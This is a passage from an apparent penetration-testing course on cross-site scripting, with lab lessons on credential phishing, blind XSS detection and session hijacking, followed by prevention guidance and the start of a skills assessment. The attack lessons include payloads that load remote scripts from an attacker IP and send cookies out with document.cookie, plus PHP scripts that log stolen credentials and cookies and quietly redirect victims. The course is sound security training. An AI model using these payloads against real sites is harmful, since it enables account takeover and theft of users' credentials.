+<p>We can now copy the final URL that should include the entire payload, and we can send it to our victims and attempt to trick them into using the fake login form. You can try visiting the URL to ensure that it will display the login form as intended. Also try logging into the above login form and see what happens.</p>
+
+<hr>
+<h2 id="section-7-h2-4" class="anchored">Credential Stealing</h2>
+<p>Finally, we come to the part where we steal the login credentials when the victim attempts to log in on our injected login form. If you tried to log into the injected login form, you would probably get the error <code>This site can’t be reached</code>. This is because, as mentioned earlier, our HTML form is designed to send the login request to our IP, which should be listening for a connection. If we are not listening for a connection, we will get a <code>site can’t be reached</code> error.</p>
+<p>So, let us start a simple <code>netcat</code> server and see what kind of request we get when someone attempts to log in through the form. To do so, we can start listening on port 80 in our Pwnbox, as follows:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo nc -lvnp 80
+listening on [any] 80 ...
+</code></pre></div><p>Now, let's attempt to login with the credentials <code>test:test</code>, and check the <code>netcat</code> output we get (<code>don't forget to replace OUR_IP in the XSS payload with your actual IP</code>):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">connect to [10.10.XX.XX] from (UNKNOWN) [10.10.XX.XX] XXXXX
+GET /?username=test&amp;password=test&amp;submit=Login HTTP/1.1
+Host: 10.10.XX.XX
+...SNIP...
+</code></pre></div><p>As we can see, we can capture the credentials in the HTTP request URL (<code>/?username=test&amp;password=test</code>). If any victim attempts to log in with the form, we will get their credentials.</p>
+<p>However, as we are only listening with a <code>netcat</code> listener, it will not handle the HTTP request correctly, and the victim would get an <code>Unable to connect</code> error, which may raise some suspicions. So, we can use a basic PHP script that logs the credentials from the HTTP request and then returns the victim to the original page without any injections. In this case, the victim may think that they successfully logged in and will use the Image Viewer as intended.</p>
+<p>The following PHP script should do what we need, and we will write it to a file on our VM that we'll call <code>index.php</code> and place it in <code>/tmp/tmpserver/</code> (<code>don't forget to replace SERVER_IP with the ip from our exercise</code>):</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'username'</span>]) &amp;&amp; <span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'password'</span>])) {
+    <span class="hljs-variable">$file</span> = <span class="hljs-title function_ invoke__">fopen</span>(<span class="hljs-string">"creds.txt"</span>, <span class="hljs-string">"a+"</span>);
+    <span class="hljs-title function_ invoke__">fputs</span>(<span class="hljs-variable">$file</span>, <span class="hljs-string">"Username: <span class="hljs-subst">{$_GET['username']}</span> | Password: <span class="hljs-subst">{$_GET['password']}</span>\n"</span>);
+    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: http://SERVER_IP/phishing/index.php"</span>);
+    <span class="hljs-title function_ invoke__">fclose</span>(<span class="hljs-variable">$file</span>);
+    <span class="hljs-keyword">exit</span>();
+}
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>Now that we have our <code>index.php</code> file ready, we can start a <code>PHP</code> listening server, which we can use instead of the basic <code>netcat</code> listener we used earlier:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">mkdir /tmp/tmpserver
+cd /tmp/tmpserver
+vi index.php #at this step we wrote our index.php file
+sudo php -S 0.0.0.0:80
+PHP 7.4.15 Development Server (http://0.0.0.0:80) started
+</code></pre></div><p>Let's try logging into the injected login form and see what we get. We see that we get redirected to the original Image Viewer page:</p>
+<p><img class="md-image" src="../../assets/media/3f/3fd2e38cb746a6f9.webp" alt="Online Image Viewer with Image URL input." width="1056" height="280" loading="lazy" decoding="async" data-full="../../assets/media/3f/3fd2e38cb746a6f9.webp" data-caption="Online Image Viewer with Image URL input."></p>
+<p>If we check the <code>creds.txt</code> file in our Pwnbox, we see that we did get the login credentials:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat creds.txt
+Username: test | Password: test
+</code></pre></div><p>With everything ready, we can start our PHP server and send the URL that includes our XSS payload to our victim, and once they log into the form, we will get their credentials and use them to access their accounts.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Session Hijacking<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Modern web applications utilize cookies to maintain a user's session throughout different browsing sessions. This enables the user to only log in once and keep their logged-in session alive even if they visit the same website at another time or date. However, if a malicious user obtains the cookie data from the victim's browser, they may be able to gain logged-in access with the victim's user without knowing their credentials.</p>
+<p>With the ability to execute JavaScript code on the victim's browser, we may be able to collect their cookies and send them to our server to hijack their logged-in session by performing a <code>Session Hijacking</code> (aka <code>Cookie Stealing</code>) attack.</p>
+<hr>
+<h2 id="section-8-h2-1" class="anchored">Blind XSS Detection</h2>
+<p>We usually start XSS attacks by trying to discover if and where an XSS vulnerability exists. However, in this exercise, we will be dealing with a <code>Blind XSS</code> vulnerability. A Blind XSS vulnerability occurs when the vulnerability is triggered on a page we don't have access to.</p>
+<p>Blind XSS vulnerabilities usually occur with forms only accessible by certain users (e.g., Admins). Some potential examples include:</p>
+<ul>
+<li>Contact Forms</li>
+<li>Reviews</li>
+<li>User Details</li>
+<li>Support Tickets</li>
+<li>HTTP User-Agent header</li>
+</ul>
+<p>Let's run the test on the web application on (<code>/hijacking</code>) in the server at the end of this section. We see a User Registration page with multiple fields, so let's try to submit a <code>test</code> user to see how the form handles the data:</p>
+<p><img class="md-image" src="../../assets/media/ed/edf5d7189aa26973.webp" alt="User Registration form with fields for name, username, password, email, and website, and a 'Register' button." width="1600" height="760" loading="lazy" decoding="async" data-full="../../assets/media/ed/edf5d7189aa26973.webp" data-caption="User Registration form with fields for name, username, password, email, and website, and a 'Register' button."></p>
+<p>As we can see, once we submit the form we get the following message:
+<img class="md-image" src="../../assets/media/19/1967e83209c9f31e.webp" alt="Thank you for registering. An Admin will review your registration request." width="1451" height="119" loading="lazy" decoding="async" data-full="../../assets/media/19/1967e83209c9f31e.webp" data-caption="Thank you for registering. An Admin will review your registration request."></p>
+<p>This indicates that we will not see how our input will be handled or how it will look in the browser since it will appear for the Admin only in a certain Admin Panel that we do not have access to. In normal (i.e., non-blind) cases, we can test each field until we get an <code>alert</code> box, like what we've been doing throughout the module. However, as we do not have access over the Admin panel in this case, <code>how would we be able to detect an XSS vulnerability if we cannot see how the output is handled?</code></p>
+<p>To do so, we can use the same trick we used in the previous section, which is to use a JavaScript payload that sends an HTTP request back to our server. If the JavaScript code gets executed, we will get a response on our machine, and we will know that the page is indeed vulnerable.</p>
+<p>However, this introduces two issues:</p>
+<ol>
+<li><code>How can we know which specific field is vulnerable?</code> Since any of the fields may execute our code, we can't know which of them did.</li>
+<li><code>How can we know what XSS payload to use?</code> Since the page may be vulnerable, but the payload may not work?</li>
+</ol>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">Loading a Remote Script</h2>
+<p>In HTML, we can write JavaScript code within the <code>&lt;script&gt;</code> tags, but we can also include a remote script by providing its URL, as follows:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">"http://OUR_IP/script.js"</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>So, we can use this to execute a remote JavaScript file that is served on our VM. We can change the requested script name from <code>script.js</code> to the name of the field we are injecting in, such that when we get the request in our VM, we can identify the vulnerable input field that executed the script, as follows:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">"http://OUR_IP/username"</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>If we get a request for <code>/username</code>, then we know that the <code>username</code> field is vulnerable to XSS, and so on. With that, we can start testing various XSS payloads that load a remote script and see which of them sends us a request. The following are a few examples we can use from <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection#blind-xss" target="_blank" rel="noopener noreferrer">PayloadsAllTheThings</a>:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">http://OUR_IP</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+'&gt;<span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">http://OUR_IP</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+"&gt;<span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">http://OUR_IP</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+javascript:eval('var a=document.createElement(\'script\');a.src=\'http://OUR_IP\';document.body.appendChild(a)')
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript"><span class="hljs-keyword">function</span> <span class="hljs-title function_">b</span>(<span class="hljs-params"></span>){<span class="hljs-built_in">eval</span>(<span class="hljs-variable language_">this</span>.<span class="hljs-property">responseText</span>)};a=<span class="hljs-keyword">new</span> <span class="hljs-title class_">XMLHttpRequest</span>();a.<span class="hljs-title function_">addEventListener</span>(<span class="hljs-string">"load"</span>, b);a.<span class="hljs-title function_">open</span>(<span class="hljs-string">"GET"</span>, <span class="hljs-string">"//OUR_IP"</span>);a.<span class="hljs-title function_">send</span>();</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span>&gt;</span><span class="language-javascript">$.<span class="hljs-title function_">getScript</span>(<span class="hljs-string">"http://OUR_IP"</span>)</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div><p>As we can see, various payloads start with an injection like <code>'&gt;</code>, which may or may not work depending on how our input is handled in the backend. As previously mentioned in the <code>XSS Discovery</code> section, if we had access to the source code (i.e., in a DOM XSS), it would be possible to precisely write the required payload for a successful injection. This is why Blind XSS has a higher success rate with DOM XSS type of vulnerabilities.</p>
+<p>Before we start sending payloads, we need to start a listener on our VM, using <code>netcat</code> or <code>php</code> as shown in a previous section:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">mkdir /tmp/tmpserver
+cd /tmp/tmpserver
+sudo php -S 0.0.0.0:80
+PHP 7.4.15 Development Server (http://0.0.0.0:80) started
+</code></pre></div><p>Now we can start testing these payloads one by one by using one of them for all of input fields and appending the name of the field after our IP, as mentioned earlier, like:</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">http://OUR_IP/fullname</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span> #this goes inside the full-name field
+<span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">http://OUR_IP/username</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span> #this goes inside the username field
+...SNIP...
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Tip: We will notice that the email must match an email format, even if we try manipulating the HTTP request parameters, as it seems to be validated on both the front-end and the back-end. Hence, the email field is not vulnerable, and we can skip testing it. Likewise, we may skip the password field, as passwords are usually hashed and not usually shown in cleartext. This helps us in reducing the number of potentially vulnerable input fields we need to test.</p>
+    </div>
+</div>
+<p>Once we submit the form, we wait a few seconds and check our terminal to see if anything called our server. If nothing calls our server, then we can proceed to the next payload, and so on. Once we receive a call to our server, we should note the last XSS payload we used as a working payload and note the input field name that called our server as the vulnerable input field.</p>
+<p><code>Try testing various remote script XSS payloads with the remaining input fields, and see which of them sends an HTTP request to find a working payload</code>.</p>
+<hr>
+<h2 id="section-8-h2-3" class="anchored">Session Hijacking</h2>
+<p>Once we find a working XSS payload and have identified the vulnerable input field, we can proceed to XSS exploitation and perform a Session Hijacking attack.</p>
+<p>A session hijacking attack is very similar to the phishing attack we performed in the previous section. It requires a JavaScript payload to send us the required data and a PHP script hosted on our server to grab and parse the transmitted data.</p>
+<p>There are multiple JavaScript payloads we can use to grab the session cookie and send it to us, as shown by <a href="https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20Injection#exploit-code-or-poc" target="_blank" rel="noopener noreferrer">PayloadsAllTheThings</a>:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-variable language_">document</span>.<span class="hljs-property">location</span>=<span class="hljs-string">'http://OUR_IP/index.php?c='</span>+<span class="hljs-variable language_">document</span>.<span class="hljs-property">cookie</span>;
+<span class="hljs-keyword">new</span> <span class="hljs-title class_">Image</span>().<span class="hljs-property">src</span>=<span class="hljs-string">'http://OUR_IP/index.php?c='</span>+<span class="hljs-variable language_">document</span>.<span class="hljs-property">cookie</span>;
+</code></pre></div><p>Using any of the two payloads should work in sending us a cookie, but we'll use the second one, as it simply adds an image to the page, which may not be very malicious looking, while the first navigates to our cookie grabber PHP page, which may look suspicious.</p>
+<p>We can write any of these JavaScript payloads to <code>script.js</code>, which will be hosted on our VM as well:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">new</span> <span class="hljs-title class_">Image</span>().<span class="hljs-property">src</span>=<span class="hljs-string">'http://OUR_IP/index.php?c='</span>+<span class="hljs-variable language_">document</span>.<span class="hljs-property">cookie</span>
+</code></pre></div><p>Now, we can change the URL in the XSS payload we found earlier to use <code>script.js</code> (<code>don't forget to replace OUR_IP with your VM IP in the JS script and the XSS payload</code>):</p>
+<div class="code-block"><div class="code-head"><span>html</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-html"><span class="hljs-tag">&lt;<span class="hljs-name">script</span> <span class="hljs-attr">src</span>=<span class="hljs-string">http://OUR_IP/script.js</span>&gt;</span><span class="hljs-tag">&lt;/<span class="hljs-name">script</span>&gt;</span>
+</code></pre></div>
+<p>With our PHP server running, we can now use the code as part of our XSS payload, send it in the vulnerable input field, and we should get a call to our server with the cookie value. However, if there were many cookies, we may not know which cookie value belongs to which cookie header. So, we can write a PHP script to split them with a new line and write them to a file. In this case, even if multiple victims trigger the XSS exploit, we'll get all of their cookies ordered in a file.</p>
+<p>We can save the following PHP script as <code>index.php</code>, and re-run the PHP server again:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">if</span> (<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'c'</span>])) {
+    <span class="hljs-variable">$list</span> = <span class="hljs-title function_ invoke__">explode</span>(<span class="hljs-string">";"</span>, <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'c'</span>]);
+    <span class="hljs-keyword">foreach</span> (<span class="hljs-variable">$list</span> <span class="hljs-keyword">as</span> <span class="hljs-variable">$key</span> =&gt; <span class="hljs-variable">$value</span>) {
+        <span class="hljs-variable">$cookie</span> = <span class="hljs-title function_ invoke__">urldecode</span>(<span class="hljs-variable">$value</span>);
+        <span class="hljs-variable">$file</span> = <span class="hljs-title function_ invoke__">fopen</span>(<span class="hljs-string">"cookies.txt"</span>, <span class="hljs-string">"a+"</span>);
+        <span class="hljs-title function_ invoke__">fputs</span>(<span class="hljs-variable">$file</span>, <span class="hljs-string">"Victim IP: <span class="hljs-subst">{$_SERVER['REMOTE_ADDR']}</span> | Cookie: <span class="hljs-subst">{$cookie}</span>\n"</span>);
+        <span class="hljs-title function_ invoke__">fclose</span>(<span class="hljs-variable">$file</span>);
+    }
+}
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>Now, we wait for the victim to visit the vulnerable page and view our XSS payload. Once they do, we will get two requests on our server, one for <code>script.js</code>, which in turn will make another request with the cookie value:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">10.10.10.10:52798 [200]: /script.js
+10.10.10.10:52799 [200]: /index.php?c=cookie=f904f93c949d19d870911bf8b05fe7b2
+</code></pre></div><p>As mentioned earlier, we get the cookie value right in the terminal, as we can see. However, since we prepared a PHP script, we also get the <code>cookies.txt</code> file with a clean log of cookies:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat cookies.txt 
+Victim IP: 10.10.10.1 | Cookie: cookie=f904f93c949d19d870911bf8b05fe7b2
+</code></pre></div><p>Finally, we can use this cookie on the <code>login.php</code> page to access the victim's account. To do so, once we navigate to <code>/hijacking/login.php</code>, we can click <code>Shift+F9</code> in Firefox to reveal the <code>Storage</code> bar in the Developer Tools. Then, we can click on the <code>+</code> button on the top right corner and add our cookie, where the <code>Name</code> is the part before <code>=</code> and the <code>Value</code> is the part after <code>=</code> from our stolen cookie:</p>
+<p><img class="md-image" src="../../assets/media/85/85261705734568da.webp" alt="Storage tab showing cookie details: Name 'cookie', Value 'f904f93c949d19d870911bf8b05fe7b2', Path '/hijacking', Size 38." width="1600" height="258" loading="lazy" decoding="async" data-full="../../assets/media/85/85261705734568da.webp" data-caption="Storage tab showing cookie details: Name 'cookie', Value 'f904f93c949d19d870911bf8b05fe7b2', Path '/hijacking', Size 38."></p>
+<p>Once we set our cookie, we can refresh the page and we will get access as the victim:</p>
+<p><img class="md-image" src="../../assets/media/34/34e815040edfb379.webp" alt="Welcome Back Admin." width="1600" height="117" loading="lazy" decoding="async" data-full="../../assets/media/34/34e815040edfb379.webp" data-caption="Welcome Back Admin."></p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>XSS Prevention<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>By now, we should have a good understanding of what an XSS vulnerability is and its different types, how to detect an XSS vulnerability, and how to exploit XSS vulnerabilities. We will conclude the module by learning how to defend against XSS vulnerabilities.</p>
+<p>As discussed previously, XSS vulnerabilities are mainly linked to two parts of the web application: A <code>Source</code> like a user input field and a <code>Sink</code> that displays the input data. These are the main two points that we should focus on securing, both in the front-end and in the back-end.</p>
+<p>The most important aspect of preventing XSS vulnerabilities is proper input sanitization and validation on both the front and back end. In addition to that, other security measures can be taken to help prevent XSS attacks.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">Front-end</h2>
+<p>As the front-end of the web application is where most (but not all) of the user input is taken from, it is essential to sanitize and validate the user input on the front-end using JavaScript.</p>
+<h4>Input Validation</h4>
+<p>For example, in the exercise of the <code>XSS Discovery</code> section, we saw that the web application will not allow us to submit the form if the email format is invalid. This was done with the following JavaScript code:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">function</span> <span class="hljs-title function_">validateEmail</span>(<span class="hljs-params">email</span>) {
+    <span class="hljs-keyword">const</span> re = <span class="hljs-regexp">/^(([^&lt;&gt;()[\]\\.,;:\s@\"]+(\.[^&lt;&gt;()[\]\\.,;:\s@\"]+)*)|(\".+\"))@((\[[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\])|(([a-zA-Z\-0-9]+\.)+[a-zA-Z]{2,}))$/</span>;
+    <span class="hljs-keyword">return</span> re.<span class="hljs-title function_">test</span>($(<span class="hljs-string">"#login input[name=email]"</span>).<span class="hljs-title function_">val</span>());
+}
+</code></pre></div><p>As we can see, this code is testing the <code>email</code> input field and returning <code>true</code> or <code>false</code> whether it matches the Regex validation of an email format.</p>
+<h4>Input Sanitization</h4>
+<p>In addition to input validation, we should always ensure that we do not allow any input with JavaScript code in it, by escaping any special characters. For this, we can utilize the <a href="https://github.com/cure53/DOMPurify" target="_blank" rel="noopener noreferrer">DOMPurify</a> JavaScript library, as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">&lt;script type=<span class="hljs-string">"text/javascript"</span> src=<span class="hljs-string">"dist/purify.min.js"</span>&gt;&lt;/script&gt;
+<span class="hljs-keyword">let</span> clean = <span class="hljs-title class_">DOMPurify</span>.<span class="hljs-title function_">sanitize</span>( dirty );
+</code></pre></div><p>This will escape any special characters with a backslash <code>\</code>, which should help ensure that a user does not send any input with special characters (like JavaScript code), which should prevent vulnerabilities like DOM XSS.</p>
+<h4>Direct Input</h4>
+<p>Finally, we should always ensure that we never use user input directly within certain HTML tags, like:</p>
+<ol>
+<li>JavaScript code <code>&lt;script&gt;&lt;/script&gt;</code></li>
+<li>CSS Style Code <code>&lt;style&gt;&lt;/style&gt;</code></li>
+<li>Tag/Attribute Fields <code>&lt;div name='INPUT'&gt;&lt;/div&gt;</code></li>
+<li>HTML Comments <code>&lt;!-- --&gt;</code></li>
+</ol>
+<p>If user input goes into any of the above examples, it can inject malicious JavaScript code, which may lead to an XSS vulnerability. In addition to this, we should avoid using JavaScript functions that allow changing raw text of HTML fields, like:</p>
+<ul>
+<li><code>DOM.innerHTML</code></li>
+<li><code>DOM.outerHTML</code></li>
+<li><code>document.write()</code></li>
+<li><code>document.writeln()</code></li>
+<li><code>document.domain</code></li>
+</ul>
+<p>And the following jQuery functions:</p>
+<ul>
+<li><code>html()</code></li>
+<li><code>parseHTML()</code></li>
+<li><code>add()</code></li>
+<li><code>append()</code></li>
+<li><code>prepend()</code></li>
+<li><code>after()</code></li>
+<li><code>insertAfter()</code></li>
+<li><code>before()</code></li>
+<li><code>insertBefore()</code></li>
+<li><code>replaceAll()</code></li>
+<li><code>replaceWith()</code></li>
+</ul>
+<p>As these functions write raw text to the HTML code, if any user input goes into them, it may include malicious JavaScript code, which leads to an XSS vulnerability.</p>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">Back-end</h2>
+<p>On the other end, we should also ensure that we prevent XSS vulnerabilities with measures on the back-end to prevent Stored and Reflected XSS vulnerabilities. As we saw in the <code>XSS Discovery</code> section exercise, even though it had front-end input validation, this was not enough to prevent us from injecting a malicious payload into the form. So, we should have XSS prevention measures on the back-end as well. This can be achieved with Input and Output Sanitization and Validation, Server Configuration, and Back-end Tools that help prevent XSS vulnerabilities.</p>
+<h4>Input Validation</h4>
+<p>Input validation in the back-end is quite similar to the front-end, and it uses Regex or library functions to ensure that the input field is what is expected. If it does not match, then the back-end server will reject it and not display it.</p>
+<p>An example of E-Mail validation on a PHP back-end is the following:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">filter_var</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'email'</span>], FILTER_VALIDATE_EMAIL)) {
+    <span class="hljs-comment">// do task</span>
+} <span class="hljs-keyword">else</span> {
+    <span class="hljs-comment">// reject input - do not display it</span>
+}
+</code></pre></div><p>For a NodeJS back-end, we can use the same JavaScript code mentioned earlier for the front-end.</p>
+<h4>Input Sanitization</h4>
+<p>When it comes to input sanitization, then the back-end plays a vital role, as front-end input sanitization can be easily bypassed by sending custom <code>GET</code> or <code>POST</code> requests. Luckily, there are very strong libraries for various back-end languages that can properly sanitize any user input, such that we ensure that no injection can occur.</p>
+<p>For example, for a PHP back-end, we can use the <code>addslashes</code> function to sanitize user input by escaping special characters with a backslash:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-title function_ invoke__">addslashes</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'email'</span>])
+</code></pre></div><p>In any case, direct user input (e.g. <code>$_GET['email']</code>) should never be directly displayed on the page, as this can lead to XSS vulnerabilities.</p>
+<p>For a NodeJS back-end, we can also use the <a href="https://github.com/cure53/DOMPurify" target="_blank" rel="noopener noreferrer">DOMPurify</a> library as we did with the front-end, as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">import</span> <span class="hljs-title class_">DOMPurify</span> <span class="hljs-keyword">from</span> <span class="hljs-string">'dompurify'</span>;
+<span class="hljs-keyword">var</span> clean = <span class="hljs-title class_">DOMPurify</span>.<span class="hljs-title function_">sanitize</span>(dirty);
+</code></pre></div><h4>Output HTML Encoding</h4>
+<p>Another important aspect to pay attention to in the back-end is <code>Output Encoding</code>. This means that we have to encode any special characters into their HTML codes, which is helpful if we need to display the entire user input without introducing an XSS vulnerability. For a PHP back-end, we can use the <code>htmlspecialchars</code> or the <code>htmlentities</code> functions, which would encode certain special characters into their HTML codes (e.g. <code>&lt;</code> into <code>&amp;lt;</code>), so the browser will display them correctly, but they will not cause any injection of any sort:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-title function_ invoke__">htmlentities</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">'email'</span>]);
+</code></pre></div><p>For a NodeJS back-end, we can use any library that does HTML encoding, like <code>html-entities</code>, as follows:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-keyword">import</span> encode <span class="hljs-keyword">from</span> <span class="hljs-string">'html-entities'</span>;
+<span class="hljs-title function_">encode</span>(<span class="hljs-string">'&lt;'</span>); <span class="hljs-comment">// -&gt; '&amp;lt;'</span>
+</code></pre></div><p>Once we ensure that all user input is validated, sanitized, and encoded on output, we should significantly reduce the risk of having XSS vulnerabilities.</p>
+<h4>Server Configuration</h4>
+<p>In addition to the above, there are certain back-end web server configurations that may help in preventing XSS attacks, such as:</p>
+<ul>
+<li>Using HTTPS across the entire domain.</li>
+<li>Using XSS prevention headers.</li>
+<li>Using the appropriate Content-Type for the page, like <code>X-Content-Type-Options=nosniff</code>.</li>
+<li>Using <code>Content-Security-Policy</code> options, like <code>script-src 'self'</code>, which only allows locally hosted scripts.</li>
+<li>Using the <code>HttpOnly</code> and <code>Secure</code> cookie flags to prevent JavaScript from reading cookies and only transport them over HTTPS.</li>
+</ul>
+<p>In addition to the above, having a good <code>Web Application Firewall (WAF)</code> can significantly reduce the chances of XSS exploitation, as it will automatically detect any type of injection going through HTTP requests and will automatically reject such requests. Furthermore, some frameworks provide built-in XSS protection, like <a href="https://learn.microsoft.com/en-us/aspnet/core/security/cross-site-scripting?view=aspnetcore-7.0" target="_blank" rel="noopener noreferrer">ASP.NET</a>.</p>
+<p>In the end, we must do our best to secure our web applications against XSS vulnerabilities using such XSS prevention techniques. Even after all of this is done, we should practice all of the skills we learned in this module and attempt to identify and exploit XSS vulnerabilities in any potential input fields, as secure coding and secure configurations may still leave gaps and vulnerabilities that can be exploited. If we practice defending the website using both <code>offensive</code> and <code>defensive</code> techniques, we should reach a reliable level of security against XSS vulnerabilities.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Skills Assessment<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>We are performing a Web Application Penetration Testing task for a company that hired you, which just released their new <code>Security Blog</code>. In our Web Application Penetration Testing plan, we reached the part where you must test the web application against Cross-Site Scripting vulnerabilities (XSS).</p>
+<p>Start the server below, make sure you are connected to the VPN, and access the <code>/assessment</code> directory on the server using the browser:</p>
+<p><img class="md-image" src="../../assets/media/99/999c60a78b35df77.webp" alt="Welcome to Security Blog. Announcement of new posts and stories from security fields, with feedback encouraged." width="1600" height="566" loading="lazy" decoding="async" data-full="../../assets/media/99/999c60a78b35df77.webp" data-caption="Welcome to Security Blog. Announcement of new posts and stories from security fields, with feedback encouraged."></p>
+<p>Apply the skills you learned in this module to achieve the following:</p>
+<ol>
+<li>Identify a user-input field that is vulnerable to an XSS vulnerability</li>
